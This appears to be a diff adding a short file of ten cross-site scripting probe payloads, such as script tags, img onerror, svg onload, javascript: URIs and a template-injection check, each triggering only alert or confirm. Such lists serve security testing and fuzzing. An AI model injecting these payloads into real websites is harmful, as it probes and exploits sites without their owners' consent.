@@ -1,0 +1,10 @@
+<script>alert(1)</script>
+"><img src=x onerror=alert(1)>
+<svg/onload=alert(1)>
+javascript:alert(1)
+<body onload=alert('xss')>
+"><svg><script>alert(1)</script>
+';alert(String.fromCharCode(88,83,83))//
+"><iframe src=javascript:alert(1)>
+<img src=x onerror=confirm(document.domain)>
+{{7*7}}<script>alert(49)</script>
